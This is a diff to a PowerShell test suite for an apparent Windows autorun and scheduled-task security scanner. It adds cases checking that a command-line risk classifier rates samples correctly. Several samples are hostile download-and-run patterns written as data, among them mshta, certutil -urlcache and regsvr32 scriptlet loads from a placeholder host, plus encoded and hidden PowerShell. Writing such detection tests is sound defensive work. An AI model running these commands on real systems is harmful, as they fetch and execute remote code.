@@ -1020,6 +1020,24 @@ try {
     $legacyOut = Compare-Baseline -BaselinePath $legacyBaseline *>&1 | Out-String
     Assert-True ($legacyOut -notmatch "Could not compare baseline" -and @($script:Findings | Where-Object { $_.Title -like "New Scheduled Task*" }).Count -eq 0) "Baseline without task/exclusion keys still loads"
 
+    Write-TestHeader "Command Line Rules"
+    $clCases = @(
+        @("C:\Users\u\AppData\Local\Temp\a.exe", "Autorun", "CRITICAL"),
+        @("C:\Users\u\AppData\Local\Temp\a.exe", "Task", "CRITICAL"),
+        @("powershell.exe -enc AAAA", "Autorun", "CRITICAL"),
+        @("powershell.exe -NoProfile -WindowStyle Hidden -File x.ps1", "Task", "CRITICAL"),
+        @("mshta.exe http://x/a.hta", "Autorun", "WARNING"),
+        @("certutil.exe -urlcache -f http://x/a a.exe", "Autorun", "WARNING"),
+        @("regsvr32.exe /s /u /i:http://x/a.sct scrobj.dll", "Task", "WARNING"),
+        @("C:\Users\u\AppData\Local\Discord\Update.exe --processStart Discord.exe", "Autorun", "INFO"),
+        @("C:\Users\u\AppData\Roaming\x\x.exe", "Task", "WARNING"),
+        @("cmd /c ec^ho hi", "Autorun", "WARNING"),
+        @("%windir%\system32\sc.exe start w32time", "Task", "INFO"),
+        @("C:\Program Files\App\app.exe --minimized", "Autorun", "INFO")
+    )
+    $clWrong = @($clCases | Where-Object { (Get-CommandLineRisk -CommandLine $_[0] -Context $_[1]).Severity -ne $_[2] } | ForEach-Object { "$($_[1]) '$($_[0])' -> $((Get-CommandLineRisk -CommandLine $_[0] -Context $_[1]).Severity)" })
+    Assert-True ($clWrong.Count -eq 0) "Autorun and task command lines are classified by one shared rule table" ($clWrong -join " | ")
+
     Write-TestHeader "Run Key Entries"
     function Get-ItemProperty { [CmdletBinding()] param([Parameter(Position = 0)][string]$Path) if ($Path -like "HKCU:*\Run") { [PSCustomObject]@{ PSPath = "x"; PSParentPath = "y"; "(default)" = ""; App = "C:\a.exe" } } }
     $runEntries = @(Get-RunKeyEntry)
